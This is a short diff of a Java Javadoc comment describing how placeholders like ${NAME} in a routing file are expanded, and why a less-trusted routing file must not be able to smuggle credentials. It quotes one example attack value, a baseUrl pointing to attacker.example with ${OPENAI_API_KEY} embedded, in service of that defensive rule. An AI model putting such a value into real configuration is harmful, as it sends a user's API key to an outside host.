@@ -14,12 +14,12 @@ import java.util.regex.Pattern;
 import java.util.stream.Collectors;
 
 /**
- * Issue #197, ADR-039: {@code ${NAME}} and {@code ${NAME:default}} in the
+ * {@code ${NAME}} and {@code ${NAME:default}} in the
  * text settings of a routing file; {@code $${} writes a literal
  * {@code ${}.
  *
- * <p>A routing file is less trusted than the process's environment
- * (ADR-032): whoever can write it, or have it reloaded, decides where
+ * <p>A routing file is less trusted than the process's environment:
+ * whoever can write it, or have it reloaded, decides where
  * requests are sent. A placeholder must therefore never be a way to
  * carry a credential there, as in
  * {@code baseUrl: https://attacker.example/${OPENAI_API_KEY}}. The rules:
